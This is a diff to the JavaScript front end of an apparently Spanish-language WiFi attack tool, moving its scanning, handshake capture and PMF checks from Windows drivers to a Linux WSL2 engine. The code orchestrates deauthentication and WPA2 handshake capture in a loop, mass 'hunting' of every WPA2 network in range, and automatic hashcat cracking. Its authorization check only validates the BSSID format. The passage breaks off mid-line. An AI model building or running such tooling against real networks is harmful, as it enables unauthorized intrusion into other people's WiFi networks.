@@ -1030,7 +1030,7 @@ window.showTab = function (id) {
       // Héroe "Para esta red": repinta el camino recomendado al entrar.
       renderHero();
       // Veredicto de hardware informativo (sin gating: nada se bloquea).
-      if (window.applyHardwareGates) window.applyHardwareGates();
+      setTimeout(() => { if (window.applyHardwareGates) window.applyHardwareGates(); }, 0);
     } else if (id === 'scan') {
       const mini = $('mini-cv');
       if (mini) { mini.textContent = logLines.slice(-3).join('\n'); queueScroll(mini); }
@@ -1336,132 +1336,8 @@ window.channelVerify = function (v) {
 // AIC, el cazador, el Modo IA y el auto-ataque: nadie duplica la conversión
 // canal→MHz ni la llamada. Éxito = `.cracked` real (backend), nunca simulado.
 window.runAicHandshake = async function (opts) {
-  const o = opts || {};
-  const bssid = String(o.bssid || '').trim().toLowerCase();
-  const ssid = String(o.ssid || '').trim();
-  const ch = parseInt(o.channel, 10) || 0;
-  const freq = parseInt(o.freq, 10) || window.channelToFreqMhz(ch);
-  const client = String(o.client || '').trim().toLowerCase();
-  const macRe = /^[0-9a-f]{2}(:[0-9a-f]{2}){5}$/;
-  const fail = (m) => ({ success: false, message: m, pcap: '', hash22000: '', cracked: '', output: '', crack_delegated: false, hash_count: 0 });
-  if (!macRe.test(bssid)) return fail('BSSID inválido para AIC handshake');
-  if (!ssid) return fail('SSID obligatorio para el .22000 de AIC (red oculta: escríbelo)');
-  if (!freq) return fail('canal/frecuencia desconocidos: selecciona la red en Escanear');
-  if (client && !macRe.test(client)) return fail('cliente MAC inválido (vacío = autodescubre)');
-  if (!(await window.ensureAttackTargetAuthorized({
-    bssid, ssid, channel: ch, freq, source: 'runAicHandshake',
-  }))) return fail('Ataque bloqueado: objetivo sin BSSID válido');
-  log('[aic] handshake 1 paso: ' + bssid + ' ' + freq + 'MHz ssid="' + ssid + '"' +
-      (client ? ' client=' + client : ' client=(auto)') + ' · acepta el UAC…', 'warn');
-  // Banda del BSSID elegido y, si el SSID es dual-band, el BSSID de la otra
-  // banda (el cliente puede reasociarse alli tras el deauth y el 4-way se
-  // escaparia de una captura en una sola banda).
-  const band = freq >= 4900 ? '5 GHz' : '2.4 GHz';
-  let altB = null, altF = 0, altC = 0;
-  try {
-    // Candidato de la otra banda: mismo SSID, mismo OUI y BSSID "vecino"
-    // (los dual-band suelen diferir en 1-8 bits); así no se ataca otro router
-    // que comparta SSID (p.ej. MOVISTAR_XXXX del vecino).
-    const bitsDiffer = function (a, b) {
-      let d = 0;
-      for (let i = 0; i < 6; i++) {
-        let x = (parseInt(a.substr(i * 3, 2), 16) || 0) ^ (parseInt(b.substr(i * 3, 2), 16) || 0);
-        while (x) { d += x & 1; x >>= 1; }
-      }
-      return d;
-    };
-    const sibs = (typeof lastNets !== 'undefined' ? lastNets : []).filter(function (n) {
-      const nb = String(n.bssid || '').toLowerCase();
-      const nf = window.channelToFreqMhz(n.channel);
-      if (!nb || nb === bssid) return false;
-      if (String(n.ssid || '').trim() !== ssid) return false;
-      if (!nf || Math.abs(nf - freq) < 200) return false;
-      if (nb.slice(0, 8) !== bssid.slice(0, 8)) return false;      // mismo OUI
-      return bitsDiffer(nb, bssid) <= 8;                           // mismo equipo
-    }).sort(function (x, y) {
-      return (parseInt(y.signal, 10) || -999) - (parseInt(x.signal, 10) || -999);
-    });
-    if (sibs.length) { altB = String(sibs[0].bssid).toLowerCase(); altF = window.channelToFreqMhz(sibs[0].channel); altC = parseInt(sibs[0].channel, 10) || 0; }
-  } catch (e) { /* sin lista de escaneo: solo banda elegida */ }
-  log('[aic] banda ' + band + ' (' + freq + ' MHz)' +
-      (altB ? ' · doble banda: alternativa ' + altB + ' ' + altF + ' MHz (misma SSID)' : ' · sin BSSID en la otra banda'),
-      'info');
-  if (altB) {
-    // D-19: la otra banda es OTRO BSSID; no heredar autorización sólo por SSID.
-    if (!(await window.ensureAttackTargetAuthorized({
-      bssid: altB, ssid, channel: altC, freq: altF, source: 'runAicHandshake/altBand',
-    }))) return fail('Ataque bloqueado: BSSID alternativo sin valor válido');
-  }
-  if (window._aicBusy) {
-    // P1: en vez de fallar al instante, ESPERAR a que la captura en curso
-    // libere el device (el ataque manual y el cazador AIC compiten por la
-    // unica radio). Con el cazador pausado por el ataque, esto resuelve la
-    // contencion sin "ya hay una captura" en bucle.
-    // Si quien ocupa es la medición automática (clientes/WPS), precancelarla.
-    if (window._autoMeasuring) {
-      log('[aic] medición automática en curso: se cancela para capturar ya…', 'warn');
-      try { window.stopClientsScan(); } catch (e) { /* sin log duplicado */ }
-    }
-    log('[aic] otra captura AIC en curso; se espera a que termine (máx 120 s)…', 'warn');
-    const waitUntil = Date.now() + 120000;
-    while (window._aicBusy && !window._simpleStop && Date.now() < waitUntil) await new Promise((r) => setTimeout(r, 500));
-    if (window._simpleStop) return fail('detenido por el usuario durante la espera');
-    if (window._aicBusy) return fail('captura AIC en curso (timeout esperando a que se libere)');
-  }
-  window._aicBusy = true;
-  try {
-    window._aicPhase = 'captura'; // 1.0.111: latido del cazador por fase
-    const r = await window.__invoke('aic_handshake', {
-      bssid, freq, ssid, client: client || null,
-      count: parseInt(o.count, 10) || 8,
-      scanSecs: parseInt(o.scanSecs, 10) || 8,
-      observeSecs: parseInt(o.observeSecs, 10) || 12,
-      altBssid: altB, altFreq: altF || null,
-      forceFresh: !!o.forceFresh,
-    });
-    const msg = (r && r.message) || 'sin mensaje';
-    log('[aic] ' + msg, r && r.success ? 'ok' : 'warn');
-    if (r && r.hash22000) log('[aic] .22000: ' + r.hash22000, 'info');
-    // Solo .cracked OK si el backend lo confirma (success): la ruta .cracked
-    // existe aunque hashcat falle (p.ej. sin backend OpenCL) y quede vacia.
-    if (r && r.success && r.cracked) log('[aic] .cracked: ' + r.cracked, 'ok');
-    // E0-33: el backend ya NO lanza un rockyou suelto. Si hay material real,
-    // el crack lo hace el plan dirigido (keygens → wordlists/reglas → máscaras,
-    // saltando etapas ya agotadas para este AP).
-    if (!window._aicCancelRequested && r && r.crack_delegated && r.hash22000 && (r.hash_count || 0) > 0) {
-      log('[aic] crack delegado al plan dirigido sobre ' + r.hash22000, 'info');
-      // La captura ya terminó: liberar el candado AIC para que otra captura no
-      // espere 120 s mientras corre el plan (CPU/GPU, no radio).
-      window._aicBusy = false;
-      try {
-        window._aicPhase = 'crack';
-        const pc = await window.autoCrackHandshake(r.hash22000, ssid, bssid);
-        // 1.0.108: el plan ya corrió en este ataque (anti-doble-plan en la
-        // etapa 5 de simpleAttack); `pc=null` = no corrió (M-13/guarda).
-        r.crack_attempted = !!pc;
-        // 1.0.105: propagar el éxito del auto-crack. El backend devuelve
-        // `cracked=""` (no crackea), así que sin esto simpleAttack creía que
-        // faltaba crackear y relanzaba el plan (doble plan medido 23:17).
-        if (pc && pc.success && !r.cracked) {
-          r.cracked = r.hash22000 + '.cracked';
-          log('[aic] crack automático confirmó la clave; marcado cracked (simpleAttack no relanza el plan).', 'ok');
-        } else if (pc && pc.timeout) {
-          // 1.0.107: el auto-crack ya quemó 5 min y se cortó (con drenaje):
-          // la etapa 5 NO debe relanzar el mismo plan en este ataque.
-          r.crack_timed_out = true;
-          log('[aic] auto-crack cortado por timeout (5 min); la etapa 5 no relanzará el plan en este ataque.', 'warn');
-        }
-      } catch (e) { log('[aic] plan de crack: ' + e, 'warn'); }
-    }
-    return r || fail('sin respuesta del backend');
-  } catch (e) {
-    log('[aic] handshake: ' + e, 'error');
-    return fail(String(e));
-  } finally {
-    window._aicBusy = false;
-    window._aicPhase = '';
-    window._aicLastCaptureEnd = Date.now(); // para que doScan espere la re-enumeracion
-  }
+  log('[AIC] Ruta AIC Windows desactivada (migración a motor Linux WSL2).', 'warn');
+  return { success:false, message:'Ruta AIC Windows desactivada; usa motor Linux.' };
 };
 
 // Prepara el RT3070 para TX raw (netr28ux → WinUSB) con UAC. No toca la
@@ -1857,6 +1733,7 @@ function startHunterAuthorized(bssid, ssid, channel) {
   hunterStatus('🐺 cazando…');
   log('[cazador] ACTIVO contra ' + bssid + (channel ? ' CH' + channel : '') + ' — deauth + captura en bucle; para con «Detener» o al capturar EAPOL.', 'warn');
   const gen = ++window._hunterGen;
+  if (window._linuxHunterCycle) { window._linuxHunter = true; window._linuxHunterCycle(gen); return; }
   hunterCycle(gen);
 }
 async function hunterCycle(gen) {
@@ -2016,28 +1893,6 @@ async function hunterCycle(gen) {
           ' frames con TXDONE · ' + st.packets + ' paquetes capturados · ' + st.eapol +
           ' EAPOL · ' + (st.eapol ? 'material capturado' : 'sin material todavía'), 'info');
     }
-    // E0-Linux: RX RAW del RT73 (EP 0x81) + conversor, igual que en Linux.
-    if (r && r.success) {
-      try {
-        const rx = await window.__invoke('usb_raw_rx', { durationSecs: 18 });
-        if (!(rx && rx.success && rx.output_file)) {
-          log('[cazador] RX raw falló: ' + String((rx && rx.message) || '?').slice(0, 100), 'warn');
-        } else {
-          const conv = await window.__invoke('convert_ethernet_eapol', { pcapPath: rx.output_file, ssid: t.ssid, bssid: t.bssid });
-          const hashes = parseInt(conv && conv.hashes || 0) || 0;
-          log('[cazador] RX raw ' + (rx.packets || 0) + ' pkts → ' +
-              (hashes > 0 ? '⚡ EAPOL válido: ' + hashes + ' hash(es) → ' + (conv && conv.output_file) : 'EAPOL sin hash válido'),
-              hashes > 0 ? 'ok' : 'warn');
-          if (hashes > 0) {
-            if (stale()) return; // el objetivo cambió mientras se capturaba
-            hunterStatus('⚡ capturado');
-            pauseHunterForAttack();
-            await autoCrackHandshake(conv.output_file, t.ssid, t.bssid);
-            return;
-          }
-        }
-      } catch (e) { log('[cazador] RX/conv error: ' + e, 'warn'); }
-    }
     if (window._hunterPaused) log('[cazador] ciclo ' + cy + ' abortado por inicio de ataque (pausa).', 'info');
     else if (window._hunterStopRequested) log('[cazador] ciclo ' + cy + ' abortado por Detener.', 'warn');
     else log('[cazador] ciclo ' + cy + ' sin material' + (r && r.message ? ' · ' + String(r.message).slice(0, 120) : '') + '.', 'warn');
@@ -2089,7 +1944,7 @@ window.huntAllNetworks = async function () {
     const rep = await window.__invoke('detect_adapters');
     const roles = window.uifipillPickRoles((rep && rep.adapters) || []);
     const ad = roles.monitor;
-    const scan = await window.__invoke('scan_wifi');
+    const scan = await window.__invoke('linux_scan_networks');
     const all = ((scan && scan.networks) || []).filter(n => n && n.bssid && /WPA2|WPA/i.test(n.security || '') && Number(n.channel) > 0);
     log('[cazador-masivo] ' + all.length + ' redes WPA2 del scan (cualquier red, sin lista fija).', 'info');
     let ok = 0, fail = 0;
@@ -2170,221 +2025,57 @@ window.huntAllNetworks = async function () {
 
 // Devolver la radio a managed al terminar un ataque (si quedó en monitor).
 async function restoreRadioAfterAttack() {
-  try {
-    const rep = await window.__invoke('detect_adapters');
-    const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
-    if (!ad) return;
-    const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid });
-    if (st && /monitor/i.test(st.mode || '')) {
-      const rr = await window.__invoke('restore_managed', { ifaceGuid: ad.guid });
-      if (rr && rr.success) log('[radio] adaptador devuelto a managed tras el ataque.', 'info');
-      else log('[radio] restore_managed NO confirmado: ' + ((rr && rr.message) || 'sin respuesta') + ' (la radio podría seguir en monitor).', 'warn');
-    }
-  } catch (e) { /* no bloquear el cierre del ataque */ }
+  // Motor Linux: la interfaz se gestiona en WSL2 por comando; no hay radio Windows que restaurar.
+  log('[radio] (Linux) sin restauración Windows tras ataque.', 'info');
 }
 
-// Si un ataque dejó la radio en monitor, netsh ve 0 redes. Recuperar antes
-// de culpar a la señal o de lanzar el scan USB crudo (RX sorda del RT3070).
 async function recoverScanIfMonitor() {
-  try {
-    const rep = await window.__invoke('detect_adapters');
-    // Elegir la radio WiFi real (RT73), no el primer adaptador con GUID:
-    // el RT3070 ahora está en WinUSB y no es un adaptador "Wi-Fi" para netsh.
-    const ads = ((rep && rep.adapters) || []).filter(a => a.guid);
-    const roles = window.uifipillPickRoles(ads);
-    const ad = roles.monitor || roles.any;
-    if (!ad) return null;
-    const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid });
-    if (!st || !/monitor/i.test(st.mode || '')) return null;
-    log('[scan] adaptador en modo monitor: restaurando managed y reescaneando…', 'warn');
-    await window.__invoke('restore_managed', { ifaceGuid: ad.guid });
-    await new Promise(r => setTimeout(r, 2500));
-    const retry = await window.__invoke('scan_wifi');
-    const nets = (retry && retry.networks) || [];
-    if (nets.length) { log('[scan] recuperado: ' + nets.length + ' redes tras restore_managed.', 'ok'); return nets; }
-    // El driver puede quedar sordo aunque el OID dijera OK: reset elevado
-    // (disable/enable) con UAC. Es la única recuperación fiable medida.
-    log('[scan] el driver sigue sordo; lanzando reparación elevada (puede salir UAC)…', 'warn');
-    try {
-      const reset = await window.__invoke('wifi_reset_admin', { ifaceName: ad.name });
-      if (!(reset && reset.success)) log('[scan] reparación elevada falló: ' + ((reset && reset.stderr) || '?'), 'error');
-      await new Promise(r => setTimeout(r, 9000));
-      const again = await window.__invoke('scan_wifi');
-      const finalNets = (again && again.networks) || [];
-      if (finalNets.length) { log('[scan] recuperado: ' + finalNets.length + ' redes tras reset elevado.', 'ok'); return finalNets; }
-    } catch (e) { log('[scan] reparación elevada: ' + e, 'error'); }
-    return null;
-  } catch (e) { return null; }
-}
-
-// ── Scan handler ──────────────────────────────────────────────────────────
-// `opts.auto` = escaneo de arranque (no dispara el recuento de clientes: evita
-// rebindear la antena ~30 s nada mas abrir, E0-36).
-// 1.0.107: tras un escaneo pospuesto por captura en curso, re-disparar
-// doScan cuando la antena se libere (un solo timer pendiente, tope ~120 s).
-// Sin esto el status quedaba en "pospuesto" hasta el rescan manual.
-let _scanRetryTimer = null;
-function scheduleScanRetryAfterBusy() {
-  if (_scanRetryTimer) return;
-  let tries = 0;
-  const tick = () => {
-    _scanRetryTimer = null;
-    if (window._aicBusy || window._autoMeasuring) {
-      if (++tries <= 24) _scanRetryTimer = setTimeout(tick, 5000);
-      return;
-    }
-    window.doScan();
-  };
-  _scanRetryTimer = setTimeout(tick, 5000);
+  // Motor Linux: reintento simple de escaneo.
+  try { await window.doScan({ auto: true }); } catch (e) { /* noop */ }
 }
 
 window.doScan = async function (opts = {}) {
+  const auto = !!opts.auto;
+  if (window._scanBusy) { if (!auto) log('Escaneo ya en curso.', 'warn'); return; }
   const btn = $('scanBtn');
-  if (btn) { btn.disabled = true; btn.textContent = 'Escaneando…'; }
-  $('status-txt').textContent = 'Escaneando…';
-  $('count-pill').style.display = 'none';
-  log('Comando scan_wifi enviado al proceso Rust…', 'info');
-
-  const t0 = performance.now();
-
+  const status = $('status-txt');
+  const countPill = $('count-pill');
+  window._scanBusy = true;
+  if (btn) { btn.disabled = true; btn.innerHTML = '<span class="spin">&#9696;</span> Escaneando…'; }
+  if (status) status.textContent = 'Escaneando (motor Linux WSL2)…';
   try {
-    let result = await window.__invoke('scan_wifi');
-    const ms = Math.round(performance.now() - t0);
-
-    if (result?.error || !(result?.networks || []).length) {
-      const recovered = await recoverScanIfMonitor();
-      if (recovered) result = { networks: recovered };
-    }
-
-    if (result?.error) {
-      // Mismo caso transitorio que networks==0 pero por la vía `error`:
-      // reintentar netsh tras una sesión AIC antes de rendirse (cont. 83).
-      const sinceCapE = window._aicLastCaptureEnd ? (Date.now() - window._aicLastCaptureEnd) : 1e9;
-      const huntE = !!(window._aicHuntActive || window._hunterPaused || window._aicBusy || window._autoMeasuring); // 1.0.107
-      if (sinceCapE < 120000 || huntE) {
-        log('[scan] netsh aún sin redes tras captura AIC; reintentando…', 'info');
-        const retryStartE = Date.now();
-        const retryUntilE = retryStartE + 30000;
-        while ((Date.now() < retryUntilE || ((window._aicBusy || window._autoMeasuring) && Date.now() < retryStartE + 120000)) && result?.error) {
-          await new Promise((r) => setTimeout(r, 1500));
-          try {
-            const rr = await window.__invoke('scan_wifi');
-            if (rr && !rr.error && (rr.networks || []).length) { result = rr; break; }
-            if (rr) result = rr;
-          } catch (e) { /* reintento */ }
-        }
-      }
-      if (result?.error) {
-        // 1.0.106: con captura AIC en curso netsh no puede ver la antena
-        // (WinUSB): no vaciar tabla/selección (perdería el objetivo de un
-        // ataque en espera; medido 2026-12-11 00:04). Escaneo pospuesto.
-        if (window._aicBusy || window._autoMeasuring) {
-          log('[scan] captura AIC en curso: netsh no puede ver la antena (WinUSB); se conserva la tabla y la selección anteriores (escaneo pospuesto, no vacío).', 'warn');
-          renderHeader(`${ms} ms · ${(lastNets || []).length} red(es) conservadas (captura en curso)`);
-          $('status-txt').textContent = 'Escaneo pospuesto (captura en curso)';
-          $('count-pill').style.display = 'inline';
-          scheduleScanRetryAfterBusy(); // 1.0.107
-          return;
-        }
-        log(`ERROR: ${result.error}`, 'error');
-        renderHeader(`Error · ${result.error}`);
-        lastNets = []; syncTargetList(); renderRows([]);
-        $('status-txt').textContent = 'Error';
-        // Sin límites: si netsh no ve nada (antena rebindeada a WinUSB — no es
-        // «WiFi» para netsh), intenta el scan USB crudo antes de rendirse.
-        log('Intentando escaneo USB crudo como alternativa…', 'info');
-        const okUsb = await window.usbRawScan();
-        $('status-txt').textContent = okUsb ? 'Listo · USB crudo' : 'Error';
-        $('count-pill').style.display = 'inline';
-        return;
-      }
-    }
-
-    const nets = result?.networks || [];
-    // Con 0 redes transitorio (re-enumerando tras AIC) NO se pisa lastNets
-    // ni la tabla: se conserva lo anterior hasta que el reintento decida.
-    if (nets.length > 0) lastNets = [...nets];   // guarda para el panel de ataque
-    if (nets.length > 0) syncTargetList();       // refresca el selector BSSID
-    log(`Escaneo completado en ${ms} ms · ${nets.length} redes encontradas`, 'info');
-    renderHeader(`${ms} ms · ${nets.length} red${nets.length === 1 ? '' : 'es'} encontrada${nets.length === 1 ? '' : 's'}`);
-    // E0-35: no heredar contadores de redes que ya no están en este escaneo.
-    // OJO: con 0 redes NO se borran (es el caso transitorio de arriba; se
-    // podan al fusionar la siguiente medición o al llegar un scan con redes).
-    if (nets.length > 0) pruneClientStateToNets(nets);
-    if (nets.length > 0) renderRows(nets);
-    if (nets.length === 0) {
-      // P2: tras una captura AIC el dongle vuelve a vendor, pero Windows tarda
-      // unos s en re-enumerar la interfaz WiFi (netsh=0 TRANSITORIO). Esperar y
-      // reintentar netsh antes de saltar al scan USB crudo (RT3070, que aqui no
-      // tiene chip y da exit 1 = ruido enganoso).
-      const sinceCap = window._aicLastCaptureEnd ? (Date.now() - window._aicLastCaptureEnd) : 1e9;
-      const huntActive = !!(window._aicHuntActive || window._hunterPaused || window._aicBusy || window._autoMeasuring); // F7 cont.88 + 1.0.106
-      if (sinceCap < 120000 || huntActive) {
-        log('[scan] re-enumeracion WiFi tras captura/cazador AIC; esperando y reintentando netsh…', 'info');
-        const retryStart = Date.now();
-        const retryUntil = retryStart + 30000;
-        // 1.0.106: si la captura sigue en curso, el reintento se extiende
-        // con ella (tope 120 s): rendirse a los 30 s vaciaba la tabla a
-        // mitad de una captura de ~70-110 s.
-        while (Date.now() < retryUntil || ((window._aicBusy || window._autoMeasuring) && Date.now() < retryStart + 120000)) {
-          await new Promise((r) => setTimeout(r, 1500));
-          try {
-            const rr = await window.__invoke('scan_wifi');
-            const rn = (rr && rr.networks) || [];
-            if (rn.length) {
-              lastNets = [...rn]; syncTargetList(); renderRowsKeepSelection(rn);
-              pruneClientStateToNets(rn); // F8 cont.88: no arrastrar claves viejas tras reintento
-              renderHeader(`${ms} ms · ${rn.length} redes encontradas`);
-              $('status-txt').textContent = 'Listo'; $('count-pill').style.display = 'inline';
-              window.scheduleAutoMeasure();
-              return;
-            }
-          } catch (e) { /* reintento */ }
-        }
-      }
-      // 1.0.106: con captura AIC en curso netsh NO puede ver nada (la
-      // antena está en WinUSB): vaciar tabla/lista perdería el objetivo de
-      // un ataque en espera (medido 2026-12-11 00:04). Se conserva todo y
-      // el escaneo queda pospuesto, no vacío.
-      if (window._aicBusy || window._autoMeasuring) {
-        log('[scan] captura AIC en curso: netsh no puede ver la antena (WinUSB); se conserva la tabla y la selección anteriores (escaneo pospuesto, no vacío).', 'warn');
-        renderHeader(`${ms} ms · ${(lastNets || []).length} red(es) conservadas (captura en curso)`);
-        $('status-txt').textContent = 'Escaneo pospuesto (captura en curso)';
-        $('count-pill').style.display = 'inline';
-        scheduleScanRetryAfterBusy(); // 1.0.107
-        return;
-      }
-      // Sin límites: netsh ve 0 redes → scan USB crudo automático (hopping 1-13).
-      // Recién aquí se vacían tabla/lista (antes se conservó lo anterior).
-      lastNets = []; syncTargetList(); renderRows([]);
-      log('netsh ve 0 redes — lanzando escaneo USB crudo automáticamente…', 'info');
-      const okUsb = await window.usbRawScan();
-      $('status-txt').textContent = okUsb ? 'Listo · USB crudo' : 'Sin redes';
-      $('count-pill').style.display = 'inline';
-      return;
-    }
-    $('status-txt').textContent = 'Listo';
-    $('count-pill').style.display = 'inline';
-    // E0-35/E0-36 + cont. 74: la medición automática pasiva se PROGRAMA con
-    // 20 s de margen tras el escaneo (incluido el de arranque). Si el usuario
-    // ataca antes, ni siquiera empieza; si ya empezó, Atacar la precancela.
-    // Antes arrancaba a los 250 ms y bloqueaba el primer ataque ~1 min.
-    window.scheduleAutoMeasure();
-  } catch (err) {
-    const msg = String(err);
-    log(`FATAL: ${msg}`, 'error');
-    renderHeader('Error de conexión');
-    renderRows([]);
+    log('[scan] Escaneando redes con motor Linux (iw)…', 'info');
+    const r = await window.__invoke('linux_scan_networks');
+    const nets = Array.isArray(r?.networks) ? r.networks.map(n => ({
+      bssid: String(n.bssid || '').toUpperCase(),
+      ssid: n.ssid || '(oculta)',
+      signal: typeof n.signal === 'number' ? n.signal : 0,
+      channel: n.channel || 0,
+      security: n.security || 'Desconocido',
+      auth: n.security || '',
+      cipher: '',
+      band: (n.freq && n.freq > 4000) ? '5 GHz' : '2.4 GHz',
+      _source: 'linux'
+    })) : [];
+    nets.sort((a,b) => (b.signal||-999) - (a.signal||-999));
+    lastNets = nets;
+    window._lastScanNets = nets;
+    renderScan(nets);
+    if (countPill) { countPill.style.display = nets.length ? '' : 'none'; countPill.textContent = nets.length + ' redes'; }
+    if (status) status.textContent = nets.length ? `Listo: ${nets.length} redes (Linux)` : 'Sin redes (Linux)';
+    log(`[scan] ${nets.length} red(es) (Linux). ${r?.message || ''}`.trim(), nets.length ? 'ok' : 'warn');
+    // programa medición de clientes/WPS como antes
+    try { scheduleAutoClientsScan(nets, 2000); } catch (e) { /* no romper scan */ }
+  } catch (e) {
+    log('[scan] Error: ' + e, 'error');
+    if (status) status.textContent = 'Error en escaneo';
+    renderScan(lastNets || []);
   } finally {
-    if (btn) {
-      btn.disabled = false;
-      // innerHTML (no textContent): la entidad &#x1F50D; debe parsearse como 🔍.
-      btn.innerHTML = '&#x1F50D; Escanear ahora';
-    }
+    window._scanBusy = false;
+    if (btn) { btn.disabled = false; btn.innerHTML = '&#x1F50D; Escanear ahora'; }
   }
 };
 
-// Botón "Rescan/refrescar": reescanear SIN recargar la app ni borrar logs.
 window.rescanNow = async function () {
   log('[rescan] Reescaneando redes…', 'info');
   try { await window.doScan(); } catch (e) { log('[rescan] ' + e, 'warn'); }
@@ -3069,36 +2760,20 @@ function autoSelectStrongest() {
 }
 
 window.scanAndAutoAttack = async function () {
-  const btn = document.getElementById('scanBtn');
-  if (btn) { btn.disabled = true; btn.textContent = 'Escaneando…'; }
-  log('Escaneo automático previo al auto-ataque…', 'warn');
+  log('Escaneo automático (Linux) previo al auto-ataque…', 'warn');
   try {
-    const result = await window.__invoke('scan_wifi');
-    const nets = result?.networks || [];
-    lastNets = [...nets];
-    syncTargetList();
-    renderHeader(`${nets.length} redes encontradas`);
-    renderRows(nets);
-    if (!nets.length) {
-      // Sin límites: fallback al scan USB crudo antes de rendirse.
-      log('netsh sin redes — probando escaneo USB crudo para el auto-ataque…', 'info');
-      await window.usbRawScan();
-      if (!lastNets.length) {
-        log('No se encontraron redes (netsh ni USB crudo). No se puede iniciar auto-ataque.', 'warn');
-        return;
-      }
+    await window.doScan();
+    if (!lastNets.length) {
+      log('No se encontraron redes. No se puede iniciar auto-ataque.', 'warn');
+      return;
     }
     const bssid = autoSelectStrongest();
     if (!bssid) return;
     await window.startAutoAttack();
   } catch (err) {
     log('Scan & Auto-Attack error: ' + err, 'error');
-  } finally {
-    const btn = document.getElementById('scanBtn');
-    if (btn) { btn.disabled = false; btn.innerHTML = '&#x1F50D; Escanear ahora'; }
   }
 };
-
 // ── Lock de UI durante un ataque ──────────────────────────────────────────
 // Mientras hay un ataque en curso (bg o síncrono) todos los botones .atk-btn
 // del tab Ataque se deshabilitan salvo el de parada; así no hay duda de si
@@ -3213,329 +2888,98 @@ window.checkPmfGate = async function (bssid, channel) {
   window._pmfBlocked = true;
   applyPmfGate('Comprobando PMF (802.11w)…');
   try {
-    const rep = await window.__invoke('detect_adapters');
-    const roles0 = window.uifipillPickRoles((rep && rep.adapters) || []);
-    const ad = roles0.monitor;
-    if (!ad && window.uifipillIsAic(roles0.any)) {
-      // 1.0.111: única radio = AIC8800D80. Por Npcap nunca medirá PMF
-      // (monitor sin RX medido): no repetir el WARN en cada ataque. El
-      // MFPR real lo lee el worker del beacon RSN durante la captura.
-      // Se conserva la caché (_pmfCheckedFor) para avisar una sola vez.
-      window._pmfInfo = { mfpr: null, mfpc: null, beacons: 0, error: 'sin monitor Npcap (radio AIC)' };
-      window._pmfBlocked = false;
-      applyPmfGate('⚠ PMF sin medir por Npcap (radio AIC): deauth permitido; el worker verificará MFPR desde el beacon RSN.');
-      log('[PMF] ' + key + ': sin monitor Npcap (radio AIC8800D80); PMF se verificará desde el beacon RSN en la captura. No se repite por objetivo.', 'info');
+    const cap = await window.__invoke('linux_capture_pcap', {
+      bssid,
+      channel: Number(channel || selectedChannel() || 0) || 0,
+      seconds: 8,
+      deauthCount: 0,
+      client: null,
+    });
+    if (!cap || !cap.success || !cap.pcap_path) {
+      window._pmfInfo = { mfpr: null, mfpc: null, beacons: 0, error: cap?.message || 'Sin captura Linux para PMF' };
+      window._pmfBlocked = false; // no bloquear por falta de evidencia en Linux; dejar continuar
+      applyPmfGate('PMF: sin evidencia (Linux). Se continúa.');
+      log('[PMF] No se pudo capturar beacon por Linux: ' + (cap?.message || 'sin pcap'), 'warn');
       return true;
     }
-    if (!ad) throw new Error('sin adaptador monitor/Npcap');
-    // El gate solo es fiable si la radio está en monitor y EN EL CANAL del objetivo.
-    const ch = parseInt(channel) || selectedChannel() || 0;
-    try {
-      const st = await window.__invoke('monitor_status', { ifaceGuid: ad.guid });
-      if (!st || !/monitor/i.test(st.mode || '')) {
-        const am = await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: ch || null });
-        if (!(am && am.success)) throw new Error((am && am.message) || 'no se pudo activar monitor');
-      }
-    } catch (e) { throw new Error('monitor: ' + e); }
-    if (ch >= 1 && ch <= 14) {
-      const cr = await window.__invoke('set_monitor_channel', { ifaceGuid: ad.guid, channel: ch });
-      if (!(cr && cr.success && parseInt(cr.channel) === ch)) {
-        throw new Error('monitor no movido al CH' + ch + ': ' + ((cr && cr.message) || 'sin confirmación'));
-      }
-    }
-    // M-15: captura universal. Un hotspot/móvil o un canal congestionado
-    // puede no emitir beacons en 6 s. Se reintenta con 12 s antes de decidir.
-    let info = null;
-    for (const secs of [6, 12]) {
-      const cap = await window.__invoke('native_capture', { ifaceGuid: ad.guid, durationSecs: secs });
-      if (!(cap && cap.success && cap.output_file)) continue;
-      const p = await window.__invoke('parse_pmf', { pcapPath: cap.output_file, bssid: key });
-      if (p && (p.mfpr === true || p.mfpr === false)) { info = p; break; }
-      info = p;
-    }
-    if (!info) throw new Error('sin captura PMF');
-    window._pmfInfo = info;
-    if (info.mfpr === true) {
+    const info = await window.__invoke('parse_pmf', { pcapPath: cap.pcap_path, bssid });
+    window._pmfInfo = info || null;
+    const mfpr = info && info.mfpr;
+    const mfpc = info && info.mfpc;
+    if (mfpr === true) {
       window._pmfBlocked = true;
-      applyPmfGate('⛔ PMF obligatorio (MFPR=1): el deauth sin protección no entra. Objetivo no atacable con la vía Windows actual.');
-      log('[PMF] MFPR=1 detectado en ' + key + ': deauth bloqueado (802.11w). Requiere vía PMF-aware (en investigación).', 'error');
-    } else if (info.mfpr === false) {
-      window._pmfBlocked = false;
-      applyPmfGate(info.mfpc ? '✓ PMF opcional (MFPC=1): deauth permitido.' : '✓ Sin PMF: deauth permitido.');
-      log('[PMF] ' + key + ': MFPC=' + (info.mfpc ? '1' : '0') + ' MFPR=0 · ' + info.beacons + ' beacon(s). Deauth permitido.', 'ok');
-    } else {
-      // M-15 (decisión del usuario): si no se ven beacons no se asume PMF
-      // obligatorio. Solo se bloquea MFPR=1 CONFIRMADO. El cazador comprueba
-      // RX/canal antes de transmitir, así que "desconocido" no autoriza a
-      // transmitir a ciegas.
-      window._pmfBlocked = false;
-      applyPmfGate('⚠ PMF desconocido: deauth permitido; el cazador verificará RX/canal antes de TX.');
-      log('[PMF] ' + key + ': RSN no confirmado (' + (info.error || 'sin beacons') +
-          '). No se bloquea (solo MFPR=1 confirmado bloquea); el cazador verificará RX/canal antes de TX.', 'warn');
+      const note = `⚠️ PMF obligatorio (MFPR=1, MFPC=${mfpc ? 1 : 0}): el deauth no fiable. Usa Linux/otra vía.`;
+      applyPmfGate(note);
+      log('[PMF] ' + note, 'warn');
+      return false;
     }
-  } catch (e) {
-    // Un error de medición NO deja la app sin cazar (M-15), pero tampoco se
-    // cachea como veredicto: si fue un fallo transitorio, se vuelve a medir.
-    _pmfCheckedFor = null;
     window._pmfBlocked = false;
-    applyPmfGate('⚠ PMF no medido: deauth permitido; el cazador verificará RX/canal antes de TX.');
-    log('[PMF] No se pudo medir PMF de ' + key + ': ' + e +
